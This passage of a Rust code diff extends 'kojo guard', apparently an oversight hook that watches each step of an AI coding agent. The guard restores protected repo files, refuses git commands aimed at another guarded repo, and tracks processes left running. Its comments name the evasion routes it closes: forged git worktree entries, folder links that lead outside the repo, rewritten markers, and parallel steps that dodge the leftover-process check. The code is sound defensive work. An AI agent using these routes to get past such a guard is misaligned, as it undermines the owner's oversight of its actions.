@@ -67,6 +67,10 @@ struct Snapshot {
     /// real folder, "link:<target>" for a symlink. A link that was here when the state was
     /// accepted is the owner's; a new or re-pointed one is undone (the link only, never its target).
     dirs: BTreeMap<String, String>,
+    /// The owner's committed folder links whose end is outside the repo, with that end as it
+    /// was when the state was checked (round 28, N98): restores through one stay inside it.
+    #[serde(default, skip_serializing_if = "BTreeMap::is_empty")]
+    owner_ends: BTreeMap<String, String>,
     /// Written by `kojo guard reset` (the owner, from a terminal) instead of deleting the
     /// record: the next step takes what it finds and records it. Since round 25 it also holds
     /// the files captured at the reset (a new worktree can start from them); they are never
@@ -594,6 +598,47 @@ fn inherit_from_main(root: &Path, state: &Path, dir: &Path, blobs: &Path) -> Res
     write_last(state, dir, &now)
 }
 
+/// Round 28 (L2): a linked worktree that could not start gets its protected repo files back from
+/// the trusted base (origin staging from the guard's own ls-remote, or the main record), for
+/// every file the base holds that differs now. Returns the paths put back.
+fn restore_from_base(root: &Path, state: &Path) -> Vec<String> {
+    let Some(main) = main_of_linked(root) else {
+        return Vec::new();
+    };
+    let main_dir = repo_dir(state, &main);
+    let Some(last) = read_signed(state, &main_dir.join("last.json"))
+        .ok()
+        .flatten()
+    else {
+        return Vec::new();
+    };
+    let r = remote_state(&main, &main_dir);
+    let Some(b) = trusted_base(&last.remotes, &r.0) else {
+        return Vec::new();
+    };
+    if !git_ok(root, &["cat-file", "-e", &format!("{b}^{{commit}}")]) {
+        return Vec::new();
+    }
+    let prot = ProtectedSet::with_globs(root, &last.globs);
+    let idx = index_lines(root);
+    let mut out = Vec::new();
+    for k in protected_keys(root, &prot, &idx) {
+        if is_outside(&k) || k.starts_with(GITDIR) || link_under(root, &k).is_some() {
+            continue;
+        }
+        let spec = format!("{b}:{k}");
+        let want = git_line(root, &["rev-parse", "--verify", "-q", &spec]);
+        if want.is_empty() {
+            continue;
+        }
+        let have = git_line(root, &["hash-object", "--", &k]);
+        if have != want && restore_from(root, &b, &k).is_ok() {
+            out.push(k);
+        }
+    }
+    out
+}
+
 /// The main checkout's saved file equals this worktree's file once main's `--root '<path>'` is
 /// swapped for this worktree's (round 27, N90).
 fn same_but_root(
@@ -779,9 +824,114 @@ fn hook_root_in(
             return Some(g.to_path_buf());
         }
     }
+    // Round 28 (M1): the project's managed repo also wins over an unmanaged repo the step runs
+    // in, so a step from an outside repo is checked (snapshot, after-check, deny rules) as the
+    // project's step.
     guarded_in(cwd, state)
-        .or_else(|| git_root.map(Path::to_path_buf))
         .or_else(|| project.and_then(|p| guarded_in(p, state)))
+        .or_else(|| git_root.map(Path::to_path_buf))
+}
+
+/// Round 28 (M1): a git command aimed at a managed repo other than the step's own with -C,
+/// --git-dir, --work-tree, GIT_DIR or GIT_WORK_TREE. The guard checks one repo per step, so such
+/// a command is refused: run it from inside that repo, where it is checked.
+pub fn foreign_git_target(raw: &str, cwd: &Path, root: Option<&Path>) -> Option<String> {
+    foreign_git_target_in(raw, cwd, root, &state_root())
+}
+
+fn foreign_git_target_in(
+    raw: &str,
+    cwd: &Path,
+    root: Option<&Path>,
+    state: &Path,
+) -> Option<String> {
+    let canon = |p: &Path| std::fs::canonicalize(p).unwrap_or_else(|_| p.to_path_buf());
+    let mine = root.map(canon);
+    let home = crate::guard::home_dir().unwrap_or_default();
+    let abs = |base: &Path, d: &str| -> PathBuf {
+        if d == "~" {
+            home.clone()
+        } else if let Some(rest) = d.strip_prefix("~/") {
+            home.join(rest)
+        } else if Path::new(d).is_absolute() {
+            PathBuf::from(d)
+        } else {
+            base.join(d)
+        }
+    };
+    let (cmds, _) = crate::guard::input_leaves(raw);
+    for c in cmds.iter().flat_map(|c| crate::shell::parse(c)) {
+        let mut argv: Vec<&str> = c.argv.iter().map(String::as_str).collect();
+        let mut assigns: Vec<&str> = c.assigns.iter().map(String::as_str).collect();
+        while let Some(first) = argv.first().map(|a| crate::shell::basename(a)) {
+            match first {
+                "command" | "builtin" | "exec" | "env" => {
+                    argv.remove(0);
+                    while argv
+                        .first()
+                        .is_some_and(|a| a.contains('=') && !a.starts_with('-'))
+                    {
+                        assigns.push(argv.remove(0));
+                    }
+                }
+                _ => break,
+            }
+        }
+        if argv.first().map(|a| crate::shell::basename(a)) != Some("git") {
+            continue;
+        }
+        let mut dir = cwd.to_path_buf();
+        let mut targets: Vec<PathBuf> = assigns
+            .iter()
+            .filter_map(|a| {
+                a.strip_prefix("GIT_DIR=")
+                    .or_else(|| a.strip_prefix("GIT_WORK_TREE="))
+            })
+            .map(|v| abs(cwd, v))
+            .collect();
+        let mut i = 1;
+        while i < argv.len() && argv[i].starts_with('-') {
+            let w = argv[i];
+            match w {
+                "-C" => {
+                    if let Some(d) = argv.get(i + 1) {
+                        dir = abs(&dir, d);
+                        targets.push(dir.clone());
+                    }
+                    i += 2;
+                    continue;
+                }
+                "--git-dir" | "--work-tree" => {
+                    if let Some(d) = argv.get(i + 1) {
+                        targets.push(abs(&dir, d));
+                    }
+                    i += 2;
+                    continue;
+                }
+                "-c" | "--namespace" | "--super-prefix" | "--config-env" => {
+                    i += 2;
+                    continue;
+                }
+                _ => {}
+            }
+            if let Some(d) = w
+                .strip_prefix("--git-dir=")
+                .or_else(|| w.strip_prefix("--work-tree="))
+            {
+                targets.push(abs(&dir, d));
+            }
+            i += 1;
+        }
+        for tg in targets {
+            let Some(g) = guarded_in(&canon(&tg), state) else {
+                continue;
+            };
+            if mine.as_ref() != Some(&g) {
+                return Some(format!("this git command is aimed at {}, a repo kojo guards, from outside it (with -C, --git-dir, --work-tree, GIT_DIR or GIT_WORK_TREE). The guard checks one repo per step, so it is refused: run it from inside that repo, where it is checked", g.display()));
+            }
+        }
+    }
+    None
 }
 
 /// The main checkout of a linked worktree, None for a main checkout or a plain repo.
@@ -800,23 +950,77 @@ fn main_of_linked(root: &Path) -> Option<PathBuf> {
 
 /// Other worktrees registered with this repo that sit inside it (round 27): each is its own repo,
 /// never content of this one. Paths relative to `root`, with forward slashes.
-fn nested_worktrees(root: &Path) -> Vec<String> {
+///
+/// Round 28 (H1): only a real worktree (see real_worktree) is dropped, and only when it sits under
+/// .claude/worktrees/ or outside every protected root. A protected root itself (.claude,
+/// .github, ...) or a folder holding one is never dropped, whatever the git folder says.
+fn nested_worktrees(root: &Path, roots: &[String]) -> Vec<String> {
     let Ok(here) = std::fs::canonicalize(root) else {
         return Vec::new();
     };
-    git(root, &["worktree", "list", "--porcelain"])
-        .unwrap_or_default()
-        .lines()
-        .filter_map(|l| l.strip_prefix("worktree "))
-        .filter_map(|w| std::fs::canonicalize(w).ok())
+    let gd = gitdir(root);
+    worktree_names(&gd)
+        .iter()
+        .filter_map(|n| real_worktree(&gd, n))
         .filter(|w| *w != here)
         .filter_map(|w| {
             w.strip_prefix(&here)
                 .ok()
                 .map(|r| r.to_string_lossy().replace('\\', "/"))
         })
-        .filter(|r| !r.is_empty())
+        .filter(|r| !r.is_empty() && nested_may_drop(r, roots))
         .collect()
+}
+
+/// A nested worktree at `rel` may leave the protected list: under .claude/worktrees/<name>, or
+/// not a protected root, inside one, or holding one.
+fn nested_may_drop(rel: &str, roots: &[String]) -> bool {
+    let low = rel.to_ascii_lowercase();
+    if let Some(name) = low.strip_prefix(".claude/worktrees/") {
+        return !name.is_empty();
+    }
+    !roots.iter().any(|r| {
+        let r = r.to_ascii_lowercase();
+        low == r || low.starts_with(&format!("{r}/")) || r.starts_with(&format!("{low}/"))
+    })
+}
+
+/// Entry names under the git folder's worktrees/.
+fn worktree_names(gd: &Path) -> Vec<String> {
+    std::fs::read_dir(gd.join("worktrees"))
+        .into_iter()
+        .flatten()
+        .flatten()
+        .filter(|e| e.file_type().is_ok_and(|f| f.is_dir()))
+        .map(|e| e.file_name().to_string_lossy().to_string())
+        .collect()
+}
+
+/// The folder of a real linked worktree registered as worktrees/<name> (round 28, H1): its
+/// gitdir file names <folder>/.git, that .git is a regular file pointing back at this entry, the
+/// entry has a HEAD, and git sees the folder as its own top level. None for anything else (a
+/// hand-written entry pointing at .claude, say).
+fn real_worktree(gd: &Path, name: &str) -> Option<PathBuf> {
+    let entry = gd.join("worktrees").join(name);
+    let dotgit = PathBuf::from(std::fs::read_to_string(entry.join("gitdir")).ok()?.trim());
+    let wt = dotgit.parent()?.to_path_buf();
+    if !std::fs::symlink_metadata(&dotgit).ok()?.is_file() || !entry.join("HEAD").is_file() {
+        return None;
+    }
+    let back = std::fs::read_to_string(&dotgit).ok()?;
+    let back = back.trim().strip_prefix("gitdir:")?.trim().to_string();
+    let back = if Path::new(&back).is_absolute() {
+        PathBuf::from(back)
+    } else {
+        wt.join(back)
+    };
+    let canon = |p: &Path| std::fs::canonicalize(p).ok();
+    if canon(&back)? != canon(&entry)? {
+        return None;
+    }
+    let top = git_line(&wt, &["rev-parse", "--show-toplevel"]);
+    let w = canon(&wt)?;
+    (canon(Path::new(&top))? == w).then_some(w)
 }
 
 fn guarded_in(cwd: &Path, state: &Path) -> Option<PathBuf> {
@@ -985,11 +1189,19 @@ pub fn reset_all(state: &Path) -> Result<usize, String> {
     dirs.sort();
     dirs.dedup();
     for p in dirs {
+        // Round 28: the repo path from the old signed record, when it maps back to this folder,
+        // so the reset record is bound to the git-folder marker like reset --repo (a copy of the
+        // pair put back later is refused).
+        let root = read_signed(state, &p.join("last.json"))
+            .ok()
+            .flatten()
+            .map(|l| PathBuf::from(l.root))
+            .filter(|r| !r.as_os_str().is_empty() && repo_dir(state, r) == p && gitdir(r).is_dir());
         if p.exists() {
             std::fs::remove_dir_all(&p)
                 .map_err(|e| format!("cannot remove {}: {e}", p.display()))?;
         }
-        write_owner_reset(state, &p, None)?;
+        write_owner_reset(state, &p, root.as_deref())?;
         n += 1;
     }
     Ok(n)
@@ -1175,7 +1387,7 @@ fn protected_keys(
     keys.extend(disk.into_iter().filter(|p| prot.hit(p).is_some()));
     // Round 27: a registered worktree inside this one (Claude's .claude/worktrees/<name>, say)
     // is its own repo, so its files are never this repo's protected paths.
-    let wts = nested_worktrees(root);
+    let wts = nested_worktrees(root, &roots);
     if !wts.is_empty() {
         keys.retain(|k| {
             let k = k.trim_end_matches('/');
@@ -1215,6 +1427,15 @@ fn gitdir_keys(gd: &Path) -> BTreeSet<String> {
     ] {
         if gd.join(f).exists() || f == "config" {
             keys.insert(format!("{GITDIR}{f}"));
+        }
+    }
+    // Round 28 (H1): a worktree entry that is not a real worktree is watched, so writing one
+    // (it could take folders out of the protected list) is a change. Real worktrees made with
+    // git worktree add are not, so making one in a step is not refused.
+    for n in worktree_names(gd) {
+        if real_worktree(gd, &n).is_none() && gd.join("worktrees").join(&n).join("gitdir").exists()
+        {
+            keys.insert(format!("{GITDIR}worktrees/{n}/gitdir"));
         }
     }
     keys
@@ -2200,10 +2421,14 @@ fn capture(root: &Path, globs: &[String], blobs: &Path) -> Snapshot {
     let gd = gitdir(root);
     let idx = index_lines(root);
     let mut files = BTreeMap::new();
+    let mut owner_ends = BTreeMap::new();
     for k in protected_keys(root, &prot, &idx) {
         let mut e = read_entry(&abs_of(root, &gd, &k), blobs, idx.get(&k));
         // Round 26 (B2): a protected path reached through a folder link inside the repo is
         // never read as the file it leads to: it is a change (drift) until the link is gone.
+        if let Some((rel, end)) = owner_link_outside(root, &k) {
+            owner_ends.insert(rel, end.to_string_lossy().to_string());
+        }
         if let Some(l) = link_under(root, &k) {
             e.wt = Some(format!(
                 "via-link:{}",
@@ -2238,6 +2463,7 @@ fn capture(root: &Path, globs: &[String], blobs: &Path) -> Snapshot {
         remote_names: remote_names(root),
         outside_config: outside_config(root),
         truncated: too_many,
+        owner_ends,
         ..Snapshot::default()
     }
 }
@@ -2264,6 +2490,27 @@ mod procs {
         comm: String,
         inside: bool,
         idle_shell: bool,
+    }
+
+    /// The agent runtime that ran this hook (round 28): the nearest ancestor that is not a shell
+    /// or kojo itself (the hook command's sh), with its start time.
+    #[cfg(target_os = "linux")]
+    pub fn agent_process() -> Option<(u32, u64)> {
+        let mut pid = stat(std::process::id())?.0;
+        for _ in 0..8 {
+            let (ppid, _, _, start) = stat(pid)?;
+            let comm = std::fs::read_to_string(format!("/proc/{pid}/comm")).unwrap_or_default();
+            if !matches!(comm.trim(), "sh" | "bash" | "dash" | "zsh" | "ksh" | "kojo") {
+                return Some((pid, start));
+            }
+            pid = ppid;
+        }
+        None
+    }
+
+    #[cfg(not(target_os = "linux"))]
+    pub fn agent_process() -> Option<(u32, u64)> {
+        None
     }
 
     /// (ppid, pgrp, sid, start time) from /proc/<pid>/stat.
@@ -2332,6 +2579,23 @@ mod procs {
     /// left out. Processes gone after a short pause (a quick git, an editor helper) are dropped.
     #[cfg(target_os = "linux")]
     pub fn lingering(root: &Path, before: &[u32], own: &[u32]) -> Vec<Proc> {
+        lingering_fp(root, before, own, &fingerprint())
+    }
+
+    /// The session variables of this hook's agent, saved with a deferred check (round 28, N96).
+    pub fn session_fingerprint() -> Vec<(String, String)> {
+        fingerprint()
+    }
+
+    /// lingering with the session variables of the step that was checked later (round 28, N96).
+    #[cfg(target_os = "linux")]
+    pub fn lingering_fp(
+        root: &Path,
+        before: &[u32],
+        own: &[u32],
+        fp: &[(String, String)],
+    ) -> Vec<Proc> {
+        let fp = fp.to_vec();
         let pick = |all: &[Raw]| -> Vec<(u32, u64, String)> {
             let mut skip = BTreeSet::new();
             let mut cur = std::process::id();
@@ -2348,7 +2612,6 @@ mod procs {
                 .collect();
             let sids: BTreeSet<u32> = src.iter().map(|p| p.sid).filter(|s| *s > 1).collect();
             let pgrps: BTreeSet<u32> = src.iter().map(|p| p.pgrp).filter(|g| *g > 1).collect();
-            let fp = fingerprint();
             let new: BTreeSet<u32> = all
                 .iter()
                 .filter(|p| !before.contains(&p.pid))
@@ -2472,6 +2735,16 @@ mod procs {
 
     #[cfg(not(target_os = "linux"))]
     pub fn lingering(_root: &Path, _before: &[u32], _own: &[u32]) -> Vec<Proc> {
+        Vec::new()
+    }
+
+    #[cfg(not(target_os = "linux"))]
+    pub fn lingering_fp(
+        _root: &Path,
+        _before: &[u32],
+        _own: &[u32],
+        _fp: &[(String, String)],
+    ) -> Vec<Proc> {
         Vec::new()
     }
 
@@ -2998,7 +3271,35 @@ fn owner_link(root: &Path, link: &Path) -> bool {
     let (Ok(end), Ok(base)) = (std::fs::canonicalize(link), std::fs::canonicalize(root)) else {
         return false;
     };
-    end.starts_with(&base) && end != base
+    // Round 28 (N98): any end but the repo itself or a folder above it (a shared config folder
+    // outside the repo is a normal layout). Restores through it stay inside that end.
+    end != base && !base.starts_with(&end)
+}
+
+/// The owner's committed folder link on the way to repo path `key` whose end is outside the
+/// repo (round 28, N98): (link path relative to the root, canonical end).
+fn owner_link_outside(root: &Path, key: &str) -> Option<(String, PathBuf)> {
+    let base = std::fs::canonicalize(root).ok()?;
+    let mut p = root.to_path_buf();
+    for c in Path::new(key).parent()?.components() {
+        p.push(c);
+        if std::fs::symlink_metadata(&p).is_ok_and(|m| m.file_type().is_symlink()) {
+            if !owner_link(root, &p) {
+                return None;
+            }
+            let end = std::fs::canonicalize(&p).ok()?;
+            if end.starts_with(&base) {
+                return None;
+            }
+            let rel = p
+                .strip_prefix(root)
+                .ok()?
+                .to_string_lossy()
+                .replace('\\', "/");
+            return Some((rel, end));
+        }
+    }
+    None
 }
 
 /// The one way the guard writes a file (round 25, N67): every component of the folder is checked
@@ -3799,6 +4100,7 @@ fn restore_entry(
     now: &Entry,
     accepted: &BTreeMap<String, String>,
     qdir: &Path,
+    owner_ends: &BTreeMap<String, String>,
 ) -> Result<Restored, String> {
     let abs = abs_of(root, gd, key);
     let mut out = Restored::default();
@@ -3826,7 +4128,22 @@ fn restore_entry(
             ));
         }
     }
-    let base = allowed_base(root, gd, key);
+    // Round 28 (N98): through the owner's committed link to a folder outside the repo, the base
+    // is that link's end as recorded when the state was checked.
+    let base = match owner_link_outside(root, key) {
+        Some((rel, end)) if !is_outside(key) && !key.starts_with(GITDIR) => {
+            match owner_ends.get(&rel) {
+                Some(e) if Path::new(e) == end => Some(end),
+                _ => {
+                    return Err(format!(
+                        "it is reached through the folder link {rel}, which did not lead to {} when the state was checked; nothing written",
+                        end.display()
+                    ))
+                }
+            }
+        }
+        _ => allowed_base(root, gd, key),
+    };
     if is_outside(key) {
         // Write or remove through a folder link only when it is the owner's: it was in the
         // accepted record, pointing at the same place. Any other link is undone before this.
@@ -3975,7 +4292,8 @@ fn restore_entry(
             let mode = f.get(1).copied().unwrap_or("");
             let sha = f.get(2).copied().unwrap_or("");
             let info = format!("{mode},{sha},{key}");
-            git(root, &["update-index", "--add", "--cacheinfo", &info])?;
+            git(root, &["update-index", "--add", "--cacheinfo", &info])
+                .map_err(|_| "its index entry could not be put back".to_string())?;
             let skip = if tag == "S" {
                 "--skip-worktree"
             } else {
@@ -3996,7 +4314,8 @@ fn restore_entry(
                     "--",
                     key,
                 ],
-            )?;
+            )
+            .map_err(|_| "its index flags could not be put back".to_string())?;
         }
     }
     Ok(out)
@@ -4314,7 +4633,17 @@ fn settle(
                 a.problems.push(format!("{name} changed outside the repo during the step. It is not put back automatically; the owner reviews it and restores it, and every step is refused until then"));
                 continue;
             }
-            match restore_entry(root, &gd, blobs, key, &p, &n, &pre.dirs, &s.qdir) {
+            match restore_entry(
+                root,
+                &gd,
+                blobs,
+                key,
+                &p,
+                &n,
+                &pre.dirs,
+                &s.qdir,
+                &pre.owner_ends,
+            ) {
                 Ok(w) => {
                     note_saved(a, key, &w);
                     a.restored.push(name);
@@ -4340,7 +4669,17 @@ fn settle(
             continue;
         }
         a.changed.push(key.clone());
-        match restore_entry(root, &gd, blobs, key, &p, &n, &pre.dirs, &s.qdir) {
+        match restore_entry(
+            root,
+            &gd,
+            blobs,
+            key,
+            &p,
+            &n,
+            &pre.dirs,
+            &s.qdir,
+            &pre.owner_ends,
+        ) {
             Ok(w) => {
                 note_saved(a, key, &w);
                 if let Some(r) = &w.replaced {
@@ -4505,7 +4844,13 @@ fn drift(
                     &now.files.get(*k).cloned().unwrap_or_default(),
                 )
         })
-        .map(|k| shown(k))
+        .map(|k| {
+            if k.starts_with(&format!("{GITDIR}worktrees/")) {
+                format!("{} (a git worktree entry that is not a real worktree: it could take folders out of the protected list)", shown(k))
+            } else {
+                shown(k)
+            }
+        })
         .collect::<BTreeSet<_>>()
         .into_iter()
         .collect();
@@ -4578,6 +4923,20 @@ fn drift(
 // ---------- the hook steps ----------
 
 const STALE_SECS: u64 = 30 * 60;
+
+/// The agent process a nonce names is still running (round 28). A nonce without one (written
+/// before round 28, or where processes cannot be read) counts as running.
+fn nonce_owner_alive(p: &Path) -> bool {
+    let body = std::fs::read_to_string(p).unwrap_or_default();
+    let mut it = body.split_whitespace().skip(1);
+    match (
+        it.next().and_then(|x| x.parse::<u32>().ok()),
+        it.next().and_then(|x| x.parse::<u64>().ok()),
+    ) {
+        (Some(pid), Some(start)) => procs::alive(pid, start).is_some(),
+        _ => true,
+    }
+}
 
 /// Touched by every after-check (round 27, N91): a step nonce older than it is not a parallel step.
 const LAST_POST: &str = "last-post";
@@ -4801,6 +5160,21 @@ pub fn before_in(raw: &str, root: &Path, state: &Path, asked: bool) -> Option<(b
     // Round 25: the marker is signed with the guard key. An unsigned one (written before round 25),
     // one a script edited, or one signed by a key that was wiped with the state folder cannot be
     // trusted for its used reset numbers.
+    // Round 28 (N96): leftover checks put off by parallel steps run here once none is in flight;
+    // what is still running joins the record's list, so the ask below fires.
+    let last_post = std::fs::metadata(dir.join(LAST_POST))
+        .and_then(|m| m.modified())
+        .ok();
+    // Kept in the record only once the record passed its checks (below), so a put-back record
+    // is never re-signed here.
+    let mut deferred_found: Vec<(u32, u64)> = Vec::new();
+    if !live_parallel(&dir, last_post) {
+        let (found, bad) = take_deferred(root, state, &dir, &[]);
+        if let Some(b) = bad.first() {
+            return Some((true, format!("{b}. This step is refused; the owner checks for leftover processes, then runs kojo guard reset --repo . from their own terminal")));
+        }
+        deferred_found = found.iter().map(|p| (p.pid, p.start)).collect();
+    }
     let mk = marker_state(root, state);
     if let Some(gap) = hook_gap(root) {
         return Some((true, format!("the guard cannot trust its own wiring: {gap}. Every step is refused until the owner fixes it from their own terminal (kojo init re-wires the hooks; remove disableAllHooks if it is set)")));
@@ -4823,8 +5197,9 @@ pub fn before_in(raw: &str, root: &Path, state: &Path, asked: bool) -> Option<(b
                     && marker_sha(root) != last.marker_sha
                     && read_marker(root).map(|m| hex::encode(Sha256::digest(m.as_bytes())))
                         != Some(last.marker_sha.clone()))
-                    // reset --all writes owner resets with no repo path, so it cannot rename
-                    // the marker's record line; those stand on their one-time number alone.
+                    // reset --all binds its owner resets too when the old record named the repo
+                    // (round 28); one with no repo path (no readable old record) cannot rename
+                    // the marker's record line, and stands on its one-time number alone.
                     || (!(last.owner_reset && last.root.is_empty())
                         && marker_rec(body).is_some_and(|r| r != file_id(&dir.join("last.json"))))) =>
         {
@@ -4856,8 +5231,18 @@ pub fn before_in(raw: &str, root: &Path, state: &Path, asked: bool) -> Option<(b
                 });
             }
             // A process an earlier step left running: kill aimed at it runs, anything else asks.
-            let alive: Vec<(u32, String)> = last
-                .lingering
+            let mut kept = last.lingering.clone();
+            for p in &deferred_found {
+                if !kept.iter().any(|q| q.0 == p.0) {
+                    kept.push(*p);
+                }
+            }
+            if kept.len() > last.lingering.len() && !matches!(verdict, Some((true, _))) {
+                let mut l = last.clone();
+                l.lingering = kept.clone();
+                let _ = write_last(state, &dir, &l);
+            }
+            let alive: Vec<(u32, String)> = kept
                 .iter()
                 .filter_map(|(pid, start)| procs::alive(*pid, *start).map(|c| (*pid, c)))
                 .collect();
@@ -4877,7 +5262,24 @@ pub fn before_in(raw: &str, root: &Path, state: &Path, asked: bool) -> Option<(b
             // exactly the main worktree's signed checked state: taking it accepts nothing new.
             if let Err(why) = inherit_from_main(root, state, &dir, &blobs) {
                 if why != NOT_LINKED {
-                    return Some((true, format!("this worktree has no record of its own yet, and it could not start from the main checkout: {why}. Nothing is accepted silently: run one step in the main checkout, or kojo guard reset --repo . here (from your own terminal, after reviewing the change)")));
+                    // Round 28 (L2): its protected files go back to the trusted base meanwhile.
+                    let put = restore_from_base(root, state);
+                    let put = if put.is_empty() {
+                        String::new()
+                    } else {
+                        format!(
+                            " Put back from the reviewed base (origin staging): {}.",
+                            put.join(", ")
+                        )
+                    };
+                    // Round 28 (N99): while the main checkout has drift, a step there is refused
+                    // too, so the message does not suggest it.
+                    let way = if why.starts_with("the main checkout has changes") {
+                        "kojo guard reset --repo . in the main checkout, as above"
+                    } else {
+                        "run one step in the main checkout, or kojo guard reset --repo . here (from your own terminal, after reviewing the change)"
+                    };
+                    return Some((true, format!("this worktree has no record of its own yet, and it could not start from the main checkout: {why}.{put} Nothing is accepted silently: {way}")));
                 }
                 return Some((true, missing_record(root, state, &dir, &format!("the guard's record for this repo is missing, and the owner did not reset it (a reset leaves a signed record; this one was deleted, with the state folder or the markers, or the repo is newly wired and not started yet; {why})"))));
             }
@@ -4904,7 +5306,15 @@ pub fn before_in(raw: &str, root: &Path, state: &Path, asked: bool) -> Option<(b
             .write(true)
             .create_new(true)
             .open(&nonce_file)
-            .and_then(|mut f| std::io::Write::write_all(&mut f, nonce.as_bytes()))
+            .and_then(|mut f| {
+                // Round 28: the nonce file also names the agent process that ran this hook, so a
+                // step counts as in flight only while that process lives.
+                let body = match procs::agent_process() {
+                    Some((p, s)) => format!("{nonce} {p} {s}"),
+                    None => nonce.clone(),
+                };
+                std::io::Write::write_all(&mut f, body.as_bytes())
+            })
             .map_err(|e| e.to_string())
     });
     if let Err(e) = created {
@@ -4947,6 +5357,86 @@ pub fn before_in(raw: &str, root: &Path, state: &Path, asked: bool) -> Option<(b
 }
 
 /// Every command in the input is kill (or pkill -P/-g/-s) aimed only at the listed pids.
+/// A step other than the one checking is in flight: a nonce newer than the last after-check
+/// whose agent process still runs.
+fn live_parallel(dir: &Path, last_post: Option<std::time::SystemTime>) -> bool {
+    std::fs::read_dir(dir)
+        .into_iter()
+        .flatten()
+        .flatten()
+        .any(|e| {
+            e.file_name().to_string_lossy().starts_with("nonce-")
+                && age_secs(&e.path()).is_some_and(|a| a < STALE_SECS)
+                && last_post.is_none_or(|lp| {
+                    e.metadata()
+                        .and_then(|m| m.modified())
+                        .is_ok_and(|m| m > lp)
+                })
+                && nonce_owner_alive(&e.path())
+        })
+}
+
+const DEFERRED: &str = "deferred-";
+
+/// Saves a skipped leftover check (round 28, N96): the step's process list and session
+/// variables, signed with the guard key.
+fn save_deferred(state: &Path, dir: &Path, id: &str, pids: &[u32]) -> Result<(), String> {
+    let k = key(state)?;
+    let body = serde_json::json!({ "pids": pids, "fp": procs::session_fingerprint() }).to_string();
+    let mac = hmac(&k, body.as_bytes());
+    write_nofollow(
+        &dir.join(format!("{DEFERRED}{id}")),
+        format!("{body}\n{mac}\n").as_bytes(),
+        0o600,
+    )
+}
+
+/// Runs and removes every saved leftover check: (processes still running, problems with a list
+/// that was changed).
+fn take_deferred(
+    root: &Path,
+    state: &Path,
+    dir: &Path,
+    own: &[u32],
+) -> (Vec<procs::Proc>, Vec<String>) {
+    let mut found: Vec<procs::Proc> = Vec::new();
+    let mut bad = Vec::new();
+    let k = key(state).ok();
+    for e in std::fs::read_dir(dir).into_iter().flatten().flatten() {
+        if !e.file_name().to_string_lossy().starts_with(DEFERRED) {
+            continue;
+        }
+        let p = e.path();
+        let text = if e.file_type().is_ok_and(|t| t.is_file()) {
+            std::fs::read_to_string(&p).unwrap_or_default()
+        } else {
+            String::new()
+        };
+        let _ = std::fs::remove_file(&p);
+        let mut parts = text.trim_end().rsplitn(2, '\n');
+        let (mac, body) = (parts.next().unwrap_or(""), parts.next().unwrap_or(""));
+        let v: Option<serde_json::Value> = k
+            .as_ref()
+            .filter(|k| !body.is_empty() && hmac(k, body.as_bytes()) == mac)
+            .and_then(|_| serde_json::from_str(body).ok());
+        let Some(v) = v else {
+            bad.push(
+                "a saved leftover process check from a parallel step was changed or is unreadable"
+                    .to_string(),
+            );
+            continue;
+        };
+        let pids: Vec<u32> = serde_json::from_value(v["pids"].clone()).unwrap_or_default();
+        let fp: Vec<(String, String)> = serde_json::from_value(v["fp"].clone()).unwrap_or_default();
+        for q in procs::lingering_fp(root, &pids, own, &fp) {
+            if !found.iter().any(|f| f.pid == q.pid) {
+                found.push(q);
+            }
+        }
+    }
+    (found, bad)
+}
+
 fn kills_only(raw: &str, pids: &[u32]) -> bool {
     let (cmds, files) = crate::guard::input_leaves(raw);
     if !files.is_empty() {
@@ -5307,13 +5797,36 @@ pub fn check_in(raw: &str, root: &Path, state: &Path) -> After {
         .flatten()
         .and_then(|s| s.marker);
     let mut marker_note = None;
-    if let Some(m0) = pre_marker
-        .as_ref()
-        .filter(|m0| had_marker.as_ref() != Some(*m0))
-    {
+    // Round 28 (N95): a parallel step rewrites the "rec" line (and may add a used line) after
+    // its own record, so only a marker that lost lasting lines, or is no longer signed, is
+    // tampering. It is put back as the union of used lines, with the current record line.
+    let used_of = |m: &str| -> BTreeSet<String> {
+        m.lines()
+            .filter(|l| l.starts_with("used "))
+            .map(str::to_string)
+            .collect()
+    };
+    let now_ok = matches!(marker_state(root, state), Marker::Ok(_));
+    if let Some(m0) = pre_marker.as_ref().filter(|m0| {
+        !now_ok
+            || !had_marker
+                .as_deref()
+                .is_some_and(|m| used_of(m).is_superset(&used_of(m0)))
+    }) {
         // Watched like a protected file: a step that edited or deleted it gets it put back (so a
         // deleted "used" line cannot reopen an old reset), and the step is reported.
-        let how = match write_marker(root, m0) {
+        let mut used = used_of(m0);
+        if now_ok {
+            used.extend(had_marker.as_deref().map(used_of).unwrap_or_default());
+        }
+        let mut body = "seen\n".to_string();
+        for u in &used {
+            body.push_str(&format!("{u}\n"));
+        }
+        if dir.join("last.json").exists() {
+            body.push_str(&format!("rec {}\n", file_id(&dir.join("last.json"))));
+        }
+        let how = match write_signed_marker(root, state, &body) {
             Ok(()) => "it was put back".to_string(),
             Err(e) => format!("it could not be put back ({e}), so every step is refused until the owner runs kojo guard reset --repo . from their own terminal"),
         };
@@ -5351,7 +5864,12 @@ fn check_steps(raw: &str, root: &Path, state: &Path) -> After {
     let id = step_id(raw);
     let snap_file = dir.join(format!("snap-{id}.json"));
     let nonce_file = dir.join(format!("nonce-{id}"));
-    let nonce = std::fs::read_to_string(&nonce_file).unwrap_or_default();
+    let nonce = std::fs::read_to_string(&nonce_file)
+        .unwrap_or_default()
+        .split_whitespace()
+        .next()
+        .unwrap_or_default()
+        .to_string();
     let snap = match read_signed(state, &snap_file) {
         Ok(Some(s)) if nonce.is_empty() || s.nonce != nonce => {
             Err("the snapshot does not carry this step's nonce (replaced or reused)".to_string())
@@ -5475,27 +5993,29 @@ fn check_steps(raw: &str, root: &Path, state: &Path) -> After {
     let last_post = std::fs::metadata(dir.join(LAST_POST))
         .and_then(|m| m.modified())
         .ok();
-    let parallel = std::fs::read_dir(&dir)
-        .into_iter()
-        .flatten()
-        .flatten()
-        .any(|e| {
-            e.file_name().to_string_lossy().starts_with("nonce-")
-                && age_secs(&e.path()).is_some_and(|a| a < STALE_SECS)
-                && last_post.is_none_or(|lp| {
-                    e.metadata()
-                        .and_then(|m| m.modified())
-                        .is_ok_and(|m| m > lp)
-                })
-        });
+    let parallel = live_parallel(&dir, last_post);
     let _ = write_nofollow(&dir.join(LAST_POST), b"post", 0o600);
     if parallel {
-        a.warnings.push("another step is still running (parallel tool calls), so leftover processes were not checked".to_string());
+        // Round 28 (N96): the check is put off, not dropped. The next after-check with no step
+        // in flight, or the next before step, runs it on this list.
+        let saved = save_deferred(state, &dir, &step_id(raw), &pre.pids);
+        a.warnings.push(match saved {
